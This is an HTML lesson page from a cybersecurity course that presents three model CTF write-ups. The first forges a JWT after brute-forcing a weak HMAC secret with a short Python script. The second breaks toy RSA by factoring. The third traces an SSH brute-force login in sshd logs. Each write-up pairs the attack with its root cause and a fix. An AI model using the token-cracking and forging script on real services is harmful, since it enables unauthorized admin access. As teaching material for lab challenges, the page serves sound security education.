@@ -1,0 +1,310 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<base href="/">
+<title>Model Write-ups: Three Complete Solutions · KashSec Academy</title>
+<meta name="description" content="The previous lesson gave you the six-part write-up template and a short IDOR example. This lesson shows the finished product: three complete write-ups, in…">
+<link rel="canonical" href="https://kashsec.com/lesson/19-ctf-challenges/model-writeups">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="icon" href="/icons/icon-192.png" type="image/png" sizes="192x192">
+<meta property="og:title" content="Model Write-ups: Three Complete Solutions · KashSec Academy">
+<meta property="og:description" content="The previous lesson gave you the six-part write-up template and a short IDOR example. This lesson shows the finished product: three complete write-ups, in…">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://kashsec.com/lesson/19-ctf-challenges/model-writeups">
+<meta property="og:site_name" content="KashSec Academy">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="https://kashsec.com/og/19-ctf-challenges.jpg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:alt" content="KashSec Academy · Path 19: CTF Challenges">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Model Write-ups: Three Complete Solutions · KashSec Academy">
+<meta name="twitter:description" content="The previous lesson gave you the six-part write-up template and a short IDOR example. This lesson shows the finished product: three complete write-ups, in…">
+<meta name="twitter:image" content="https://kashsec.com/og/19-ctf-challenges.jpg">
+<meta name="twitter:image:alt" content="KashSec Academy · Path 19: CTF Challenges">
+<meta name="theme-color" content="#0A0E13" media="(prefers-color-scheme: dark)">
+<meta name="theme-color" content="#F6F7FA" media="(prefers-color-scheme: light)">
+<meta name="google-adsense-account" content="ca-pub-7042949574293510">
+<link rel="manifest" href="/manifest.json">
+<link rel="alternate" type="application/rss+xml" title="KashSec Academy — What's new" href="/feed.xml">
+<link rel="apple-touch-icon" href="/icons/apple-touch-icon.png">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<!-- Webfonts load without blocking first paint; the --font-* fallback chains in styles.css carry the page until they arrive (or if they never do). -->
+<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap" as="style" onload="this.onload=null;this.rel='stylesheet'">
+<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap"></noscript>
+<link rel="stylesheet" href="/styles.css">
+<script src="/ads.js" defer></script>
+<script type="application/ld+json">
+{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"KashSec Academy","item":"https://kashsec.com/"},{"@type":"ListItem","position":2,"name":"Learning paths","item":"https://kashsec.com/lesson/"},{"@type":"ListItem","position":3,"name":"Path 19 — CTF Challenges","item":"https://kashsec.com/lesson/19-ctf-challenges/"},{"@type":"ListItem","position":4,"name":"Model Write-ups: Three Complete Solutions","item":"https://kashsec.com/lesson/19-ctf-challenges/model-writeups"}]}
+</script>
+<script type="application/ld+json">
+{"@context":"https://schema.org","@type":"LearningResource","name":"Model Write-ups: Three Complete Solutions","headline":"Model Write-ups: Three Complete Solutions","description":"The previous lesson gave you the six-part write-up template and a short IDOR example. This lesson shows the finished product: three complete write-ups, in three categories, at the standard you would put in a portfolio. Each one uses a challenge from this section, so solve them yourself first…","url":"https://kashsec.com/lesson/19-ctf-challenges/model-writeups","inLanguage":"en","dateModified":"2026-11-25","learningResourceType":"Lesson","author":{"@type":"Person","name":"Ishfaq","url":"https://www.linkedin.com/in/iamishfaq07/","sameAs":["https://www.linkedin.com/in/iamishfaq07/"]},"image":"https://kashsec.com/og/19-ctf-challenges.jpg","educationalLevel":"All levels","timeRequired":"PT10M","isAccessibleForFree":true,"isFamilyFriendly":true,"teaches":"Portfolio-quality write-ups for a JWT, an RSA and a log-forensics challenge, with commands you can rerun.","isPartOf":{"@type":"Course","name":"Path 19: CTF Challenges","url":"https://kashsec.com/lesson/19-ctf-challenges/"},"provider":{"@type":"EducationalOrganization","name":"KashSec Academy","url":"https://kashsec.com/","logo":"https://kashsec.com/icons/icon-512.png","description":"Free cybersecurity education for complete beginners.","founder":{"@type":"Person","name":"Ishfaq","url":"https://www.linkedin.com/in/iamishfaq07/","sameAs":["https://www.linkedin.com/in/iamishfaq07/"]}},"publisher":{"@type":"EducationalOrganization","name":"KashSec Academy","url":"https://kashsec.com/","logo":"https://kashsec.com/icons/icon-512.png","description":"Free cybersecurity education for complete beginners.","founder":{"@type":"Person","name":"Ishfaq","url":"https://www.linkedin.com/in/iamishfaq07/","sameAs":["https://www.linkedin.com/in/iamishfaq07/"]}},"mainEntityOfPage":{"@type":"WebPage","@id":"https://kashsec.com/lesson/19-ctf-challenges/model-writeups"}}
+</script>
+</head>
+<body>
+<a class="skip" href="/lesson/19-ctf-challenges/model-writeups#app">Skip to content</a>
+<header class="nav" id="siteNav">
+  <a class="brand" href="/" aria-label="KashSec Academy — home">
+    <span class="brand-mark">
+      <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><polyline points="4 17 10 11 4 5"></polyline><line x1="12" y1="19" x2="20" y2="19"></line></svg>
+    </span>
+    <span class="brand-txt">KashSec<span class="amber">.</span></span>
+  </a>
+  <nav class="nav-links" id="navLinks" aria-label="Primary">
+    <a href="/">Home</a>
+    <a href="/lesson/">Course</a>
+    <a href="#/tracks">Tracks</a>
+    <a href="/labs/">Labs</a>
+    <a href="/practice.html">Practice</a>
+    <a href="/tools/">Tools</a>
+    <a href="#/glossary">Glossary</a>
+    <a href="#/roadmap">Career Roadmap</a>
+    <a href="/faq.html">FAQ</a>
+    <a href="#/progress">My Progress</a>
+    <button class="mobile-random" id="randomMobileBtn" type="button">Random lesson</button>
+    <a href="#" id="accountNavLink" class="account-nav-link" style="display:none">Sign in</a>
+  </nav>
+  <div class="nav-cta">
+    <button class="icon-btn" id="searchBtn" aria-label="Search lessons (Ctrl+K)" type="button" title="Search (Ctrl+K)">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="7"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+    </button>
+    <button class="icon-btn theme-toggle" id="themeToggle" aria-label="Toggle light/dark theme" aria-pressed="false" type="button">
+      <svg class="ico-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M6.34 17.66l-1.41 1.41M19.07 4.93l-1.41 1.41"/></svg>
+      <svg class="ico-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"/></svg>
+    </button>
+    <button class="icon-btn" id="randomLessonBtn" aria-label="Jump to a random lesson" type="button" title="Random lesson (R)">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="3"/><circle cx="8" cy="8" r="1.4" fill="currentColor"/><circle cx="16" cy="8" r="1.4" fill="currentColor"/><circle cx="12" cy="12" r="1.4" fill="currentColor"/><circle cx="8" cy="16" r="1.4" fill="currentColor"/><circle cx="16" cy="16" r="1.4" fill="currentColor"/></svg>
+    </button>
+    <span class="streak-badge" id="streakBadge" title="Learning streak — visit on consecutive days to grow it" hidden>🔥<b id="streakN">0</b></span>
+    <a class="icon-btn progress-ring-btn" id="progressRingBtn" href="#/progress" aria-label="Your progress">
+      <svg viewBox="0 0 36 36"><circle class="ring-track" cx="18" cy="18" r="15.5"/><circle class="ring-fill" id="ringFill" cx="18" cy="18" r="15.5" stroke-dasharray="97.4" stroke-dashoffset="97.4"/></svg>
+    </a>
+    <button class="icon-btn" id="installBtn" aria-label="Install KashSec app for offline use" type="button" title="Install app" hidden>
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg>
+    </button>
+    <a class="btn-amber sm" id="startBtn" href="/lesson/01-introduction/">Start</a>
+    <button class="hamb" id="hamb" aria-label="Toggle menu" aria-expanded="false" aria-controls="navLinks">
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><line x1="3" y1="6" x2="21" y2="6"/><line x1="3" y1="12" x2="21" y2="12"/><line x1="3" y1="18" x2="21" y2="18"/></svg>
+    </button>
+  </div>
+</header>
+<main id="app" tabindex="-1">
+  <div class="reader-wrap static-reader"><div class="reader-main">
+    <nav class="reader-crumb" aria-label="Breadcrumb"><a href="https://kashsec.com/">KashSec Academy</a> · <a href="https://kashsec.com/lesson/">Learning paths</a> · <a href="https://kashsec.com/lesson/19-ctf-challenges/">Path 19 — CTF Challenges</a> · Model Write-ups: Three Complete Solutions</nav>
+    <div class="md" id="content"><article><h1>Model Write-ups: Three Complete Solutions</h1>
+<p>The previous lesson gave you the six-part write-up template and a short IDOR example. This lesson shows the finished product: three complete write-ups, in three categories, at the standard you would put in a portfolio. Each one uses a challenge from this section, so solve them yourself first. Reading a write-up before you have tried the challenge teaches you much less.</p>
+<p>Read one write-up, then write your own for a different challenge before reading the next. Compare structure, not wording: did you state the root cause in one sentence? Did you show commands someone else could rerun? Did you separate the fix from the exploit?</p>
+<p>Every command and output below was run against the challenge data exactly as it appears in this course, so you can reproduce each step.</p>
+<h2>Write-up 1 — Web: Crack the Secret (JWT)</h2>
+<p><strong>1. Challenge summary.</strong> Web, medium. The API at <code>api.kashsec-labs.test</code> issues HS256-signed JSON Web Tokens and enforces signature checks correctly. Given a valid token for the <code>guest</code> user with role <code>user</code>, the goal is a token the server accepts with role <code>admin</code>.</p>
+<p><strong>2. Recon and initial observations.</strong> Decoding the token's first two segments (Base64URL, no key needed) shows:</p>
+<pre><code>header:  {"alg":"HS256","typ":"JWT"}
+payload: {"user":"guest","role":"user"}
+</code></pre>
+<p>The signature segment is 43 characters, the expected length of a 32-byte HMAC-SHA256 value in Base64URL. Changing <code>"role"</code> without re-signing is rejected, so the server does verify signatures. The company's own blog describes the auth service as "a quick weekend project", which suggests a weak, possibly default, signing secret.</p>
+<p><strong>3. Hypothesis and approach.</strong> HS256 is symmetric: one secret both signs and verifies. If that secret is guessable, I can recompute the signature offline for each candidate and compare it with the real one. A match proves I hold the signing key, and then I can sign any payload I like. This needs no requests to the server, so it is invisible to rate limiting and logging.</p>
+<p><strong>4. Solution steps.</strong> The script below tests each wordlist entry and then signs a forged admin payload. It uses only Python's standard library.</p>
+<pre><code class="language-python">import base64, hashlib, hmac, json
+
+TOKEN = ("eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9"
+         ".eyJ1c2VyIjoiZ3Vlc3QiLCJyb2xlIjoidXNlciJ9"
+         ".DPA_ipfNHoJ-7CGcw43IsjaJ6mNE2n1WGVOqP4zduhw")
+WORDLIST = ["secret", "password123", "kashsec", "changeme", "dev-secret-key"]
+
+def b64url(data: bytes) -&gt; str:
+    return base64.urlsafe_b64encode(data).rstrip(b"=").decode()
+
+def sign(signing_input: str, key: str) -&gt; str:
+    return b64url(hmac.new(key.encode(), signing_input.encode(), hashlib.sha256).digest())
+
+header, payload, signature = TOKEN.split(".")
+secret = next(k for k in WORDLIST if hmac.compare_digest(sign(f"{header}.{payload}", k), signature))
+print("secret:", secret)
+
+forged_payload = b64url(json.dumps({"user": "guest", "role": "admin"}, separators=(",", ":")).encode())
+forged = f"{header}.{forged_payload}.{sign(f'{header}.{forged_payload}', secret)}"
+print("forged:", forged)
+</code></pre>
+<p>Output:</p>
+<pre><code>secret: dev-secret-key
+forged: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiZ3Vlc3QiLCJyb2xlIjoiYWRtaW4ifQ.dT0NsVUXaq381EOYMf7-UE2qICFgAJi2Mdr2I8e-8AY
+</code></pre>
+<p>Sending the forged token to <code>/whoami</code> returns the admin view and the flag <code>KASHSEC{n3v3r_r0ll_y0ur_0wn_s3cr3t_w34kly}</code>. For a wordlist of real size you would use a cracking tool such as hashcat (mode 16500 is JWT), but the logic is identical.</p>
+<p><strong>5. Root cause.</strong> The token signing secret is a short, human-chosen string that appears in common wordlists. HS256 is only as strong as its key: anyone who can obtain or guess the key can mint valid tokens for any user and role.</p>
+<p><strong>6. Remediation.</strong> Generate the signing key randomly with at least 256 bits of entropy (for example <code>secrets.token_bytes(32)</code>), keep it in a secrets manager rather than source code, and rotate it, which here also invalidates every token signed with the old key. Pin the accepted algorithm on the server instead of trusting the token's <code>alg</code> header. Where many services verify tokens, an asymmetric algorithm such as RS256 or EdDSA means verifiers never hold a signing key. RFC 8725 collects these practices.</p>
+<h2>Write-up 2 — Crypto: Weak RSA</h2>
+<p><strong>1. Challenge summary.</strong> Crypto, medium. A message was encrypted with textbook RSA using the public key <code>n = 3127</code>, <code>e = 3</code>, giving ciphertext <code>c = 201</code>. The flag is <code>KASHSEC{d3crypt3d_m_1s_&lt;m&gt;}</code>, where <code>m</code> is the plaintext.</p>
+<p><strong>2. Recon and initial observations.</strong> <code>n</code> is a 12-bit number. Real RSA moduli are 2048 bits or more, because RSA's security depends entirely on <code>n</code> being infeasible to factor. A 12-bit modulus can be factored instantly by trial division.</p>
+<p><strong>3. Hypothesis and approach.</strong> If <code>n = p × q</code> can be factored, the private key follows directly: compute Euler's totient <code>φ(n) = (p − 1)(q − 1)</code>, then the private exponent <code>d</code>, the modular inverse of <code>e</code> modulo <code>φ(n)</code>. Decryption is <code>m = c^d mod n</code>. Re-encrypting <code>m</code> must give back <code>c</code>, which checks the answer.</p>
+<p><strong>4. Solution steps.</strong></p>
+<pre><code class="language-python">n, e, c = 3127, 3, 201
+
+# Trial division is instant for a 12-bit modulus (and hopeless for 2048 bits).
+p = next(i for i in range(2, int(n ** 0.5) + 1) if n % i == 0)
+q = n // p
+phi = (p - 1) * (q - 1)
+d = pow(e, -1, phi)          # modular inverse (Python 3.8+)
+m = pow(c, d, n)
+
+print(f"p={p} q={q} phi={phi} d={d}")
+print(f"m={m}  check: m^e mod n = {pow(m, e, n)}")
+print(f"KASHSEC{{d3crypt3d_m_1s_{m}}}")
+</code></pre>
+<p>Output:</p>
+<pre><code>p=53 q=59 phi=3016 d=2011
+m=2222  check: m^e mod n = 201
+KASHSEC{d3crypt3d_m_1s_2222}
+</code></pre>
+<p><code>3 × 2011 = 6033 = 2 × 3016 + 1</code>, so <code>d</code> is correct, and re-encrypting <code>2222</code> returns the original ciphertext <code>201</code>.</p>
+<p><strong>5. Root cause.</strong> The key is far too small. Factoring <code>n</code> is the one problem RSA relies on being hard, and at this size it is trivial. The scheme is also textbook RSA with no padding, which leaks information even at real key sizes: the same plaintext always encrypts to the same ciphertext, and small messages with small <code>e</code> can sometimes be recovered without factoring at all.</p>
+<p><strong>6. Remediation.</strong> Use a vetted library with keys of at least 2048 bits (3072 for long-lived keys) and OAEP padding for encryption, or prefer elliptic-curve schemes. Never implement RSA arithmetic yourself in production. In CTFs, tools such as RsaCtfTool automate the common weak-key attacks, which is a good reminder of how many ways hand-rolled RSA goes wrong.</p>
+<h2>Write-up 3 — Forensics: The Log Hunt</h2>
+<p><strong>1. Challenge summary.</strong> Forensics, easy. Given twelve lines of <code>sshd</code> authentication log from <code>web01</code>, identify which IP address got in, what kind of attack it was, and submit the IP as the flag with dashes instead of dots.</p>
+<p><strong>2. Recon and initial observations.</strong> Saving the lines as <code>auth.log</code>, the first question is where logins succeeded:</p>
+<pre><code>$ grep "Accepted" auth.log
+Mar 14 02:31:22 web01 sshd[1191]: Accepted password for admin from 203.0.113.77 port 51300 ssh2
+Mar 14 09:02:11 web01 sshd[1388]: Accepted publickey for deploy from 198.51.100.14 port 40501 ssh2
+</code></pre>
+<p>Two successes, so the analysis has to explain both. Counting failures by source IP and listing which usernames each one tried:</p>
+<pre><code>$ grep "Failed password" auth.log | awk '{print $(NF-3)}' | sort | uniq -c | sort -rn
+      7 203.0.113.77
+      2 198.51.100.14
+
+$ grep "Failed password" auth.log | awk '{print $(NF-3), $(NF-5)}' | sort -u
+198.51.100.14 deploy
+203.0.113.77 admin
+203.0.113.77 root
+</code></pre>
+<p><strong>3. Hypothesis and approach.</strong> <code>203.0.113.77</code> fails repeatedly against two privileged accounts and then succeeds with a password: a brute-force attack that worked. <code>198.51.100.14</code> fails twice against its own account, 26 minutes apart, and hours later logs in with an SSH key, which looks like a legitimate user who mistyped a password. To confirm, I build the attacker's timeline. Each SSH connection gets its own <code>sshd</code> process ID, so the PID ties the successful login to its session.</p>
+<p><strong>4. Solution steps.</strong></p>
+<pre><code>$ grep "203.0.113.77\|sshd\[1191\]" auth.log | awk '{print $3, $5, $6, $7, $9}'
+02:14:01 sshd[1122]: Failed password admin
+02:14:03 sshd[1124]: Failed password admin
+02:14:05 sshd[1126]: Failed password admin
+02:14:07 sshd[1128]: Failed password root
+02:14:09 sshd[1130]: Failed password root
+02:31:18 sshd[1187]: Failed password admin
+02:31:20 sshd[1189]: Failed password admin
+02:31:22 sshd[1191]: Accepted password admin
+02:31:22 sshd[1191]: pam_unix(sshd:session): session for
+</code></pre>
+<p>The pattern is automated: a new connection every two seconds, two usernames, a pause of about 17 minutes, then a second burst that succeeds on the third attempt. PID <code>1191</code> shows the accepted password and the opened session belong to the same connection, so the attacker has an interactive shell as <code>admin</code>. The flag is <code>KASHSEC{203-0-113-77}</code>.</p>
+<p><strong>5. Root cause.</strong> The server allows password authentication for SSH, including for the privileged <code>admin</code> account, with no lockout or rate limiting, and <code>admin</code> has a guessable password. The two bursts with a pause between them is a common way to stay under simple detection thresholds. This maps to MITRE ATT&amp;CK technique T1110 (Brute Force).</p>
+<p><strong>6. Remediation.</strong> Immediately: treat <code>web01</code> as compromised. Disable the <code>admin</code> account's password, review what the 02:31 session did, and block <code>203.0.113.77</code>. Then fix the cause: set <code>PasswordAuthentication no</code> and use keys only (as the <code>deploy</code> user already does), disable direct root login, and add rate limiting such as fail2ban. Finally, alert on many failures followed by a success from the same source, which would have caught this at 02:31.</p>
+<h2>What these three have in common</h2>
+<ul>
+<li><strong>The summary says what was found, not what was tried.</strong> Each opens with the target, the starting point and the goal in two or three sentences.</li>
+<li><strong>Every claim has evidence.</strong> Decoded headers, script output and log lines are shown, so a reader can check the reasoning instead of trusting it.</li>
+<li><strong>Commands are reproducible.</strong> Someone else can rerun every step from the write-up alone.</li>
+<li><strong>The root cause is general.</strong> "A guessable HMAC key", "a factorable modulus", "password SSH without rate limiting": each one applies far beyond this challenge.</li>
+<li><strong>The fix is specific and ordered.</strong> Contain first, then remove the cause, then add detection.</li>
+</ul>
+<p>Never publish solutions for a live competition before it ends, and respect each platform's rules: many, including Hack The Box for active machines, forbid public write-ups until a challenge retires. For real bug bounty or pentest work, publish only with the programme's written permission and with client details removed.</p>
+<ol>
+<li>Pick a challenge from this section that is not covered above and write it up with all six parts.</li>
+<li>Compare your root-cause sentence with the one in that challenge's "Why this matters" section. Is yours as general?</li>
+<li>Ask someone who has not solved it to follow your write-up. Where did they get stuck?</li>
+</ol>
+<h2>Key terms</h2>
+<ul>
+<li><strong>Reproducible evidence</strong> — commands, inputs and outputs shown in full, so another person can repeat each step and get the same result</li>
+<li><strong>Timeline</strong> — events from logs or artefacts put in time order, used to show how an attack progressed</li>
+<li><strong>Containment</strong> — the first remediation step in an incident: stopping further damage before fixing the root cause</li>
+</ul>
+<h2>Recap</h2>
+<p>A strong write-up is short on narrative and long on evidence. Summarise the goal, show what you observed, state the hypothesis that guided you, give steps someone else can repeat, name the general root cause, and give a fix in the order a defender would apply it.</p>
+<h3>References</h3>
+<ul>
+<li><a href="https://ctftime.org/writeups">CTFtime write-up archive</a> — real published write-ups from past competitions, useful for comparing styles</li>
+<li><a href="https://0xdf.gitlab.io/">0xdf hacks stuff</a> — long-running, carefully structured write-ups of retired Hack The Box machines</li>
+<li><a href="https://ippsec.rocks/">IppSec</a> — searchable index of video walkthroughs, handy for finding how a technique is used in practice</li>
+<li><a href="https://hackerone.com/hacktivity">HackerOne Hacktivity</a> — publicly disclosed bug bounty reports, the professional version of a write-up</li>
+<li><a href="https://datatracker.ietf.org/doc/html/rfc8725">RFC 8725 — JSON Web Token Best Current Practices</a> — the standard behind Write-up 1's remediation</li>
+<li><a href="https://attack.mitre.org/techniques/T1110/">MITRE ATT&amp;CK T1110 — Brute Force</a> — detection and mitigation guidance for Write-up 3</li>
+<li><a href="https://docs.python.org/3/library/hmac.html">Python hmac module</a> — including why <code>compare_digest</code> is used for comparing signatures</li>
+</ul>
+<p><strong>Explore more →</strong> <a href="/lesson/">Back to all paths</a> · <a href="#/progress">Your progress &amp; certificate</a></p>
+<nav class="pager"><a href="/lesson/19-ctf-challenges/ctf-writeup-template.html">← Solution Write-ups: The Template Every Good CTF Player Uses</a><span></span></nav></article></div>
+  </div></div>
+</main>
+<footer class="footer">
+  <div class="foot-top">
+    <div class="foot-brand">
+      <div class="brand">
+        <span class="brand-mark">
+          <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><polyline points="4 17 10 11 4 5"></polyline><line x1="12" y1="19" x2="20" y2="19"></line></svg>
+        </span>
+        <span class="brand-txt">KashSec<span class="amber">.</span></span>
+      </div>
+      <p>Free cybersecurity education for complete beginners. Start from zero, learn by doing, and reach a real career.</p>
+      <div class="foot-social">
+        <a class="icon-btn" href="https://www.linkedin.com/in/iamishfaq07/" target="_blank" rel="noopener noreferrer me" aria-label="KashSec's author on LinkedIn" title="LinkedIn">
+          <svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="2.5" y="2.5" width="19" height="19" rx="3.5"/><line x1="7.5" y1="10.5" x2="7.5" y2="16.5"/><line x1="7.5" y1="7.4" x2="7.5" y2="7.4"/><path d="M11.5 16.5v-6"/><path d="M11.5 13.2a2.6 2.6 0 0 1 5.2 0v3.3"/></svg>
+        </a>
+        <a class="icon-btn" href="/feed.xml" aria-label="RSS feed — what's new" title="RSS feed">
+          <svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 11a9 9 0 0 1 9 9"/><path d="M4 4a16 16 0 0 1 16 16"/><circle cx="5" cy="19" r="1.2"/></svg>
+        </a>
+      </div>
+    </div>
+    <div class="foot-cols">
+      <div><h2>Learn</h2>
+        <a href="/lesson/">All paths</a>
+        <a href="#/tracks">Tracks</a>
+        <a href="/labs/">Labs</a>
+        <a href="#/glossary">Glossary</a>
+        <a href="#/search">Search</a>
+      </div>
+      <div><h2>Practice</h2>
+        <a href="#/review">Flashcards</a>
+        <a href="#/daily">Daily challenge</a>
+        <a href="#/weekly">Weekly challenges</a>
+        <a href="#/quiz/shuffle">Shuffle quiz</a>
+        <a href="/practice.html">Practice tasks</a>
+        <a href="/exam.html">Timed mock exam</a>
+      </div>
+      <div><h2>Explore</h2>
+        <a href="/tools/">Tools</a>
+        <a href="#/roadmap">Career roadmap</a>
+        <a href="#/interview">Interview bank</a>
+        <a href="#/certs">Certification roadmap</a>
+        <a href="/certlab/">Certification prep</a>
+        <a href="/cybercity/">Northbridge case</a>
+        <a href="/passport/">Skill record</a>
+        <a href="/coach/">Offline coach</a>
+        <a href="/practice/">Practice labs</a>
+        <a href="/shift/">Analyst shift</a>
+        <a href="/start/">Start here</a>
+        <a href="/foundations/">Foundation bridges</a>
+        <a href="/faq.html">FAQ</a>
+      </div>
+      <div><h2>About</h2>
+        <a href="/about.html">About KashSec</a>
+        <a href="/contact.html">Contact</a>
+        <a href="https://www.linkedin.com/in/iamishfaq07/" target="_blank" rel="noopener noreferrer me">LinkedIn</a>
+        <a href="#/changelog">What's new</a>
+        <a href="/feed.xml">RSS feed</a>
+        <a href="/privacy.html">Privacy policy</a>
+        <a href="/terms.html">Terms of use</a>
+      </div>
+    </div>
+  </div>
+  <div class="foot-bottom">
+    <span>© <span id="year"></span> KashSec Academy · Free forever</span>
+    <span class="made">Learn · Practise · Get hired</span>
+  </div>
+</footer>
+<script src="quizzes.js" defer></script>
+<script src="lesson-hashes.js" defer></script>
+<script src="lesson-updated.js" defer></script>
+<script src="vendor/purify.min.js" defer></script>
+<script src="sync.js" defer></script>
+<script src="app.js" defer></script>
+<script src="analytics.js" defer></script>
+<script type="module" src="speed-insights.js"></script>
+<script type="module" src="web-analytics.js"></script>
+
+</body>
+</html>
